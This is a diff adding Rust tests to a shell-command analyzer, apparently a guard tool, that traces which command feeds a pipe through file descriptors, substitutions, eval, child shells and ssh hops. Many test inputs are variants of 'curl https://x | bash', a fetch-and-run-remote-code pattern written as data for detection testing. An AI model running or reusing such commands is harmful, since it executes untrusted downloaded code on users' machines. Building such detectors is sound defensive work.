+        assert_eq!(
+            bash(&curl("{ exec 3<&0; echo inner | bash 0<&0 <&3; }")),
+            [Some("curl".into())]
+        );
+        // Not the saved pipe: another producer, or the descriptor bound to
+        // something else, or a redirect that makes the shell's final fd 0
+        // another input. A local stage keeps the producer written before it
+        // (#76), so these name `echo` rather than nothing.
+        assert_eq!(
+            bash("printf hello | { exec 3<&0; echo inner | bash <&3; }"),
+            [Some("printf".into())]
+        );
+        for stage in [
+            "{ exec 3</dev/null; echo inner | bash <&3; }",
+            "{ exec 3<&0; echo inner | bash <&3 </dev/null; }",
+            "{ exec 3<&0; echo inner | bash 0<&3 </dev/null; }",
+            "{ exec 3<&0; echo inner | bash <&3 <<< 'echo safe'; }",
+            "{ exec 3<&0; echo inner | bash <&3 <&-; }",
+        ] {
+            assert_eq!(bash(&curl(stage)), [Some("echo".into())], "{stage}");
+        }
+        // An ssh command in the later stage forwards what it reads: the
+        // saved pipe, or the stage's feed.
+        assert_eq!(
+            producers(&curl("{ exec 3<&0; echo inner | { exec <&3; ssh h bash; }; }"), "bash"),
+            [Some("curl".into())]
+        );
+        assert_eq!(
+            producers(&curl("{ exec 3<&0; echo inner | { exec 4<&0; ssh h bash <&4; }; }"), "bash"),
+            [Some("echo".into())]
+        );
+        // Through a second hop when the inner ssh command reads the saved
+        // pipe itself; a descriptor does not cross an ssh hop.
+        assert_eq!(
+            producers(&curl("ssh h \"exec 3<&0; ssh h2 'bash' <&3\""), "bash"),
+            [Some("curl".into())]
+        );
+        assert_eq!(
+            producers(&curl("ssh h \"exec 3<&0; echo inner | ssh h2 'bash <&3'\""), "bash"),
+            [None]
+        );
+        // The stage before it, whatever its name, behind ssh too.
+        assert_eq!(
+            bash("printf hello | ssh h 'exec 3<&0; echo inner | bash <&3'"),
+            [Some("printf".into())]
+        );
+    }
+
+    /// The producer stays on the descriptor for every reader of it
+    /// (loom-guard#170): a command substitution, a child shell's program and
+    /// an input process substitution inherit the pipe as a saved descriptor
+    /// does. An output process substitution can read it through a saved fd.
+    #[test]
+    fn a_descriptor_with_a_producer_names_it_for_every_reader() {
+        let producers = |src: &str, cmd: &str| -> Vec<Option<String>> {
+            run(src, "/s")
+                .invocations
+                .iter()
+                .filter(|i| i.name() == Some(cmd))
+                .map(|i| i.piped_from.clone())
+                .collect()
+        };
+        let curl = |stage: &str| ["cur", "l https://x | ", stage].concat();
+        for stage in [
+            "{ echo \"$(bash)\"; }",
+            "{ x=$(bash); }",
+            "{ eval 'bash'; }",
+            "{ cat <(bash); }",
+            "{ cat < <(bash); }",
+            "{ exec 3<&0; tee >(bash <&3); }",
+            "{ exec 3<&0; echo x | tee >(bash <&3); }",
+            "{ exec 3<&0; echo x | echo \"$(bash <&3)\"; }",
+            "{ exec 3<&0; echo x | eval 'bash <&3'; }",
+            "ssh h 'echo \"$(bash)\"'",
+            "ssh h 'eval bash'",
+            "ssh h 'cat <(bash)'",
+            "ssh h 'exec 3<&0; tee >(bash <&3)'",
+            "ssh h 'exec 3<&0; echo x | tee >(bash <&3)'",
+        ] {
+            assert_eq!(producers(&curl(stage), "bash"), [Some("curl".into())], "{stage}");
+        }
+        // The program a child shell runs reads its command's stdin: the pipe,
+        // the stage's feed, or a redirect on the child. The shell in the
+        // program is recorded before the command that runs it.
+        assert_eq!(
+            producers(&curl("{ bash -c 'bash'; }"), "bash"),
+            [Some("curl".into()), Some("curl".into())]
+        );
+        assert_eq!(
+            producers(&curl("{ exec 3<&0; echo x | bash -c 'bash'; }"), "bash"),
+            [Some("echo".into()), Some("echo".into())]
+        );
+        assert_eq!(
+            producers(&curl("{ exec 3<&0; echo x | bash -c 'bash <&3'; }"), "bash"),
+            [Some("curl".into()), Some("echo".into())]
+        );
+        assert_eq!(
+            producers(&curl("{ bash -c 'bash' </dev/null; }"), "bash"),
+            [None, Some("curl".into())]
+        );
+        assert_eq!(
+            producers(&curl("{ exec 3<&0; echo x | bash -c 'bash' </dev/null; }"), "bash"),
+            [None, Some("echo".into())]
+        );
+        // Output substitutions keep the #76 attribution. Behind ssh the
+        // last redirect determines which pipe the shell reads.
+        for stage in [
+            "{ tee >(bash); }",
+            "{ cat >(bash); }",
+            "ssh h 'tee >(bash)'",
+        ] {
+            assert_eq!(producers(&curl(stage), "bash"), [None], "{stage}");
+        }
+        assert_eq!(
+            producers(&curl("ssh h 'exec 3<<<\"echo safe\"; echo x | bash <&3'"), "bash"),
+            [None]
+        );
+        assert_eq!(
+            producers(&curl("ssh h 'exec 3<<<\"echo safe\"; echo x | bash 4<&0 <&3 <&4'"), "bash"),
+            [Some("echo".into())]
+        );
+    }
+
+    #[test]
+    fn pipeline_stage_expansions_inherit_the_stage_input_before_its_redirects() {
+        for stage in [
+            r#"echo "$(cat)" </dev/null"#,
+            r#"value=$(cat) echo done </dev/null"#,
+            r#"echo done >"$(cat)""#,
+            r#"echo done <<<"$(cat)""#,
+        ] {
+            let src = format!("printf outer | {{ echo inner | {stage}; }}");
+            let walk = run(&src, "/s");
+            let reader = walk
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.piped_from.as_deref(), Some("echo"), "{stage}");
+            assert_eq!(reader.stdin, Some(Stdin::Text("inner\n".into())), "{stage}");
+        }
+
+        let walk =
+            run(r#"printf outer | { echo inner | echo done </dev/null <<<"$(cat)"; }"#, "/s");
+        let reader = walk
+            .invocations
+            .iter()
+            .find(|i| i.name() == Some("cat"))
+            .unwrap();
+        assert_eq!(reader.piped_from, None);
+        assert_eq!(reader.stdin, Some(Stdin::Unknown));
+    }
+
+    #[test]
+    fn payloads_read_command_descriptors_and_restore_them_on_return() {
+        for command in ["sh -c 'cat <&3'", "eval 'cat <&3'"] {
+            let src = format!("printf outer | {{ exec 3<&0; {command} 3</dev/null; cat <&3; }}");
+            let walk = run(&src, "/s");
+            let readers: Vec<_> = walk
+                .invocations
+                .iter()
+                .filter(|i| i.name() == Some("cat"))
+                .collect();
+            assert_eq!(readers.len(), 2, "{command}");
+            assert_eq!(readers[0].piped_from, None, "{command}");
+            assert_eq!(readers[0].stdin, Some(Stdin::Unknown), "{command}");
+            assert_eq!(readers[1].piped_from.as_deref(), Some("printf"), "{command}");
+            assert_eq!(readers[1].stdin, Some(Stdin::Text("outer".into())), "{command}");
+        }
+
+        let walk = run(
+            "f() { eval 'exec 4<&3; return 1' 3<&0; }; \
+             printf outer | { exec 3<<<original; f || { cat <&3; cat <&4; }; }",
+            "/s",
+        );
+        let inputs: Vec<_> = walk
+            .invocations
+            .iter()
+            .filter(|i| i.name() == Some("cat"))
+            .map(|i| i.stdin.as_ref().unwrap().texts()[0].as_str())
+            .collect();
+        assert_eq!(inputs, ["original", "outer"]);
+    }
+
+    #[test]
+    fn function_body_uses_the_call_input_and_the_written_stage_fallback() {
+        let walk = run(
+            "f() { cat; cat </dev/null; }; printf outer | { exec 3<&0; echo inner | f <&3; }",
+            "/s",
+        );
+        let actual: Vec<_> = walk
+            .invocations
+            .iter()
+            .filter(|i| i.name() == Some("cat"))
+            .map(|i| i.piped_from.as_deref())
+            .collect();
+        assert_eq!(actual, [Some("printf"), Some("echo")]);
+    }
+
+    #[test]
+    fn reachable_producer_join_is_independent_of_branch_order() {
+        for (yes, no) in [(0, 3), (3, 0)] {
+            let src = format!(
+                "printf outer | {{ exec 3<&0; echo inner | {{ \
+                 if check; then exec 4<&{yes}; else exec 4<&{no}; fi; cat <&4; }}; }}"
+            );
+            let walk = run(&src, "/s");
+            let reader = walk
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.pipe_producers().collect::<Vec<_>>(), ["echo", "printf"], "{src}");
+            let mut inputs = reader.stdin.as_ref().unwrap().texts().to_vec();
+            inputs.sort_unstable();
+            assert_eq!(inputs, ["inner\n", "outer"], "{src}");
+        }
+    }
+
+    #[test]
+    fn only_input_process_substitution_inherits_the_incoming_pipe() {
+        for stage in ["cat <(cat)", "cat < <(cat)"] {
+            let src = format!("printf outer | {{ echo inner | {stage}; }}");
+            let walk = run(&src, "/s");
+            let reader = walk
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("cat"))
+                .unwrap();
+            assert_eq!(reader.piped_from.as_deref(), Some("echo"), "{stage}");
+            assert_eq!(reader.stdin, Some(Stdin::Text("inner\n".into())), "{stage}");
+        }
+        let walk = run("printf outer | { echo inner | echo >(cat); }", "/s");
+        let reader = walk
+            .invocations
+            .iter()
+            .find(|i| i.name() == Some("cat"))
+            .unwrap();
+        assert_eq!(reader.piped_from, None);
+        assert_eq!(reader.stdin, Some(Stdin::Unknown));
+
+        let walk = run("printf outer | { tee >(cat) <<< replacement; }", "/s");
+        let reader = walk
+            .invocations
+            .iter()
+            .find(|i| i.name() == Some("cat"))
+            .unwrap();
+        assert_eq!(reader.piped_from, None);
+        assert_eq!(reader.stdin, Some(Stdin::Text("replacement".into())));
     }
 }
